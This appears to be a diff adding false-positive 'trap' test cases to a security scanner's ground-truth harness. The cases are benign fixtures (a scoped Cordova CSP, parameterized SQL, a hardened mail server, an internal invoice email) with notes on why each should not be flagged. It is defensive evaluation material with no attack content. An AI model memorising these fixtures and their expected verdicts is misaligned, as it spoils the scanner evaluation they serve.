+                 '"android.intent.category.DEFAULT"/>'
+                 '<data android:scheme="https" '
+                 'android:host="example.com" android:pathPrefix="/app"/>'
+                 "</intent-filter></activity>"),
+             note="verified App Link + signature-guarded provider"),
+    TrapCase("mobile", "wave7-cordova-scoped-csp",
+             _w7_mobile_files({
+                 "res/xml/config.xml": (
+                     '<?xml version="1.0"?>'
+                     '<widget id="com.example.w7" version="1.0.0">'
+                     '<access origin="https://api.example.com"/>'
+                     '<allow-navigation href="https://example.com/*"/>'
+                     "</widget>"),
+                 "assets/www/cordova.js": "var cordova={};",
+                 "assets/www/index.html": (
+                     '<meta http-equiv="Content-Security-Policy" '
+                     'content="default-src \'self\'; '
+                     'script-src \'self\'">'),
+             }),
+             note="Cordova origins scoped, restrictive CSP present"),
+    TrapCase("osint_defense", "wave7-legit-login-listing",
+             _osint({
+                 "owned_domains": ["corp.example"],
+                 "files": ["public_html/index.html",
+                           "public_html/login.php",
+                           "public_html/css/site.css",
+                           "public_html/images/logo.png"],
+                 "pages": [{"name": "login.html", "host": "corp.example",
+                            "html": (
+                                '<form action="https://auth.corp.example'
+                                '/login" method="post">'
+                                '<input type="password" name="p">'
+                                "</form>")}],
+             }),
+             note="owned login page posting to owned auth host"),
+    TrapCase("osint_defense", "wave7-own-subdomain-unrelated",
+             _osint({
+                 "owned_domains": ["corp.example"],
+                 "candidate_domains": ["corp.example",
+                                       "login.corp.example",
+                                       "totally-different.invalid"],
+                 "texts": ["Contact support@corp.example or "
+                           "sales@corp.example for help."],
+             }),
+             note="own subdomain and role mailboxes are not exposure"),
+    TrapCase("osint_defense", "wave7-strong-dns-shape",
+             _osint(_W7_OSINT_CLEAN),
+             note="reject DMARC, strict alignment, enforcing MTA-STS"),
+    TrapCase("email_security", "wave7-password-prose-everyone-off",
+             _email({"chat": {
+                 "platform": "discord", "everyone_mention": False,
+                 "external_guest_access": False,
+                 "retention_enabled": True,
+                 "ediscovery_enabled": True,
+                 "audit_log_enabled": True,
+                 "messages": [{"channel": "general",
+                               "text": "password is required, "
+                                       "password is expired for "
+                                       "old accounts"}]}}),
+             note="policy prose is not a credential; mentions off"),
+    TrapCase("email_security", "wave7-generic-banner-imaps-only",
+             _email({"mail_server": {
+                 "hostname": "mail.corp.example", "open_relay": False,
+                 "mynetworks": "10.0.0.0/8", "starttls": True,
+                 "smtpd_tls_security_level": "encrypt",
+                 "smtpd_tls_auth_only": True, "vrfy_enabled": False,
+                 "banner": "220 mail.corp.example ESMTP ready",
+                 "imap_cleartext": False, "mta_sts": True,
+                 "tls_rpt": True}}),
+             note="generic banner, no cleartext mailbox protocol"),
+    TrapCase("email_security", "wave7-bec-single-signal-internal",
+             _email({
+                 "owned_domains": ["corp.example"],
+                 "messages": [{
+                     "headers": {
+                         "From": "Billing <billing@corp.example>",
+                         "Reply-To": "billing@corp.example",
+                         "Subject": "Invoice 1042",
+                         "Message-ID": "<1@corp.example>",
+                         "Date": "Mon, 01 Dec 2025 10:00:00 +0000",
+                         "Authentication-Results":
+                             "mx; spf=pass; dkim=pass; dmarc=pass"},
+                     "body": "Invoice 1042 for the wire transfer "
+                             "service is attached. Terms net 30."}]}),
+             note="payment language alone from internal sender"),
+    TrapCase("sast_whitebox", "wave7-js-sanitized-dom-ldap",
+             _w7_sast({"safe.js": """
+app.get('/s', (req, res) => {
+  const name = req.query.name;
+  db.query("SELECT * FROM t WHERE n = ?", [name]);
+  el.textContent = req.query.html;
+  const id = parseInt(req.query.id, 10);
+  ldapClient.search("dc=ex",
+      {filter: "(uid=" + id + ")"}, cb);
+});
+"""}),
+             note="bound params, textContent, numeric-cast LDAP filter"),
+    TrapCase("sast_whitebox", "wave7-java-php-equality-nosql",
+             _w7_sast({
+                 "Safe.java": """
+public class Safe {
+  void h(HttpServletRequest request) {
+    String q = request.getParameter("q");
+    mongoCollection.find(new Document("name", q));
+    engine.eval("1 + 1");
+    new java.net.URL("https://example.com/feed");
+  }
+}
+""",
+                 "safe.php": """<?php
+$q = $_GET['q'];
+$coll->findOne(array('name' => $q));
+echo htmlspecialchars($q);
+""",
+             }),
+             note="equality NoSQL filters, constant eval/URL"),
+    TrapCase("sast_whitebox", "wave7-go-url-time-parse-not-template",
+             _w7_sast({"safe.go": """
+package main
+func h(w http.ResponseWriter, r *http.Request) {
+  u, _ := url.Parse(r.FormValue("u"))
+  t, _ := time.Parse("2006-01-02", r.FormValue("d"))
+  tmpl := template.Must(template.ParseFiles("page.html"))
+  _ = u; _ = t; _ = tmpl
+}
+"""}),
+             note="url/time Parse and ParseFiles are not template text"),
+])
+
+
+
 def run_groundtruth(include_traps: bool = True) -> Dict[str, ModuleScore]:
     """Measure detection + false positives for every specialist module."""
     scores: Dict[str, ModuleScore] = {m: ModuleScore(m) for m in MODULES}
